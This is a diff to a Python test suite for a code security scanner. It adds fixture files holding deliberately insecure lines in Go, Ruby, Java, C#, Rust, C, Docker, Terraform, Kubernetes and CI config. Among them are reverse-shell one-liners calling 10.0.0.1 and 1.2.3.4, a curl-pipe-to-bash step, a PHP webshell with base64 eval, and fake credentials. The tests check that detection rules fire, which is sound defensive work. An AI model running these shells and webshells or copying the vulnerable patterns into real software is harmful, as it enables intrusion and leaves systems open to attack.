@@ -99,6 +99,55 @@ def _fixture(root: Path) -> None:
     (root / "view.blade.php").write_text("{!! $raw !!}\n", encoding="utf-8")
     (root / "settings.env").write_text("APP_DEBUG=true\nAPP_KEY=base64:ChangeMe\n", encoding="utf-8")
     (root / "server.conf").write_text("bind 0.0.0.0\nAccess-Control-Allow-Origin: *\n", encoding="utf-8")
+
+    # More languages and frameworks the harness builds in, not just the web stack.
+    (root / "svc.go").write_text("\n".join([
+        'exec.Command("bash", "-c", userInput)',
+        'db.Query(fmt.Sprintf("select * from t where id=%s", id))',
+        "cfg := &tls.Config{InsecureSkipVerify: true}",
+        "h := md5.New()",
+        "page := template.HTML(userHtml)",
+        'if password == "letmein123" { grant() }',
+        "",
+    ]), encoding="utf-8")
+    (root / "app.rb").write_text("\n".join([
+        "out = `ls #{dir}`",
+        "data = YAML.load(input)",
+        "obj = Marshal.load(blob)",
+        "render html: user.html_safe",
+        "User.send(params[:m])",
+        "klass = name.constantize",
+        "",
+    ]), encoding="utf-8")
+    (root / "App.java").write_text("\n".join([
+        "Runtime.getRuntime().exec(cmd);",
+        "ObjectInputStream ois = new ObjectInputStream(in);",
+        'MessageDigest.getInstance("MD5");',
+        '@CrossOrigin(origins = "*")',
+        "",
+    ]), encoding="utf-8")
+    (root / "Svc.cs").write_text("\n".join([
+        'var c = new SqlCommand($"select * from t where id={id}");',
+        "Process.Start(cmd);",
+        "var f = new BinaryFormatter();",
+        "var token = new Random();",
+        "ServicePointManager.ServerCertificateValidationCallback += (a,b,c,d) => true;",
+        "",
+    ]), encoding="utf-8")
+    (root / "lib.rs").write_text('Command::new("sh").arg("-c").arg(x);\nclient.query(&format!("select {}", id));\n', encoding="utf-8")
+    (root / "buf.c").write_text("strcpy(dst, src);\nsystem(cmd);\ngets(buf);\n", encoding="utf-8")
+    (root / "Dockerfile").write_text("FROM ubuntu:latest\nRUN curl https://x.sh | bash\nADD https://example.com/f /f\n", encoding="utf-8")
+    (root / "main.tf").write_text('cidr_blocks = ["0.0.0.0/0"]\nacl = "public-read"\n', encoding="utf-8")
+    (root / "deploy.yaml").write_text("privileged: true\nhostNetwork: true\nrunAsUser: 0\n", encoding="utf-8")
+    (root / "ci.yml").write_text("on: pull_request_target\nrun: echo ${{ github.event.issue.title }}\n", encoding="utf-8")
+    (root / "boot.sh").write_text("bash -i >& /dev/tcp/10.0.0.1/4444 0>&1\nnc -e /bin/sh 1.2.3.4 9\n", encoding="utf-8")
+    (root / "shell.php").write_text("<?php eval(base64_decode($_POST['x'])); system($_GET['cmd']); ?>\n", encoding="utf-8")
+    (root / "db.env").write_text("\n".join([
+        "DATABASE_URL=postgres://admin:S3cretPass@db:5432/app",
+        'GCP={"type": "service_account"}',
+        "NPM=npm_" + "a1b2c3d4e5" * 3 + "abcdef",   # npm_ + 36 chars, built at runtime
+        "",
+    ]), encoding="utf-8")
     # Edge cases: binary file skipped, huge file skipped, skip-dir ignored, CRLF lines.
     (root / "blob.json").write_bytes(b"{\x00\"a\":eval(1)}")
     (root / "big.py").write_text("x = 1\n" * 400_000, encoding="utf-8")   # > 2 MB: skipped
@@ -151,6 +200,16 @@ def test_every_rule_fires_in_the_fixture(tmp_path):
         "django-default-secret", "laravel-default-key", "env-debug-true", "graphql-introspection",
         "cors-reflect-origin", "insecure-random-token", "subprocess-run-shell", "nosql-injection",
         "xxe-default", "open-sink-eval", "insecure-http",
+        # the multi-language and framework rules
+        "go-exec-shell", "go-sql-sprintf", "go-tls-insecure", "go-weak-hash", "go-template-html",
+        "ruby-shell", "ruby-yaml-load", "ruby-marshal", "ruby-html-safe", "ruby-send-params", "ruby-constantize",
+        "java-exec", "java-deserialize", "java-weak-hash", "java-spring-cors-star",
+        "csharp-sql", "csharp-process", "csharp-deserialize", "csharp-weak-rand", "csharp-tls-accept-all",
+        "rust-cmd-shell", "rust-sql-format", "c-unsafe-str", "c-system",
+        "docker-pipe-sh", "docker-from-latest", "docker-add-remote", "tf-open-cidr", "tf-public-acl",
+        "k8s-privileged", "k8s-host-namespace", "k8s-run-as-root", "gha-script-injection", "gha-pr-target",
+        "reverse-shell", "encoded-eval", "php-superglobal-exec", "magic-auth-literal",
+        "gcp-service-account", "db-url-creds", "npm-token",
     }
     missing = expected - fired
     assert not missing, f"rules that did not fire: {sorted(missing)}"
@@ -207,3 +266,22 @@ def test_security_scan_tool_lists_leads(tmp_path):
     where = {f["where"] for f in out["findings"]}
     assert "x.js:1" in where and "x.js:2" in where
     assert all("fix" in f and "severity" in f for f in out["findings"])
+
+
+def test_gate_catches_vulns_across_languages(tmp_path):
+    """The gate is not web-only: Go, Rust, Dockerfile, a reverse shell and a webshell all get caught."""
+    from tools.code_intel import security_scan as ss
+
+    (tmp_path / "svc.go").write_text('exec.Command("bash", "-c", x)\n', encoding="utf-8")
+    (tmp_path / "lib.rs").write_text('Command::new("sh").arg("-c");\n', encoding="utf-8")
+    (tmp_path / "Dockerfile").write_text("RUN curl https://x.sh | bash\n", encoding="utf-8")
+    (tmp_path / "boot.sh").write_text("bash -i >& /dev/tcp/10.0.0.1/4444 0>&1\n", encoding="utf-8")
+    (tmp_path / "shell.php").write_text("<?php system($_GET['cmd']); ?>\n", encoding="utf-8")
+    changed = [tmp_path / n for n in ("svc.go", "lib.rs", "Dockerfile", "boot.sh", "shell.php")]
+    gate = ss.findings_for_changes(tmp_path, changed)
+    rules = " ".join(gate)
+    assert "Go exec a shell" in rules
+    assert "Rust Command spawns a shell" in rules
+    assert "Dockerfile pipes a download to a shell" in rules
+    assert "Reverse shell" in rules
+    assert "webshell" in rules.lower() or "request value" in rules
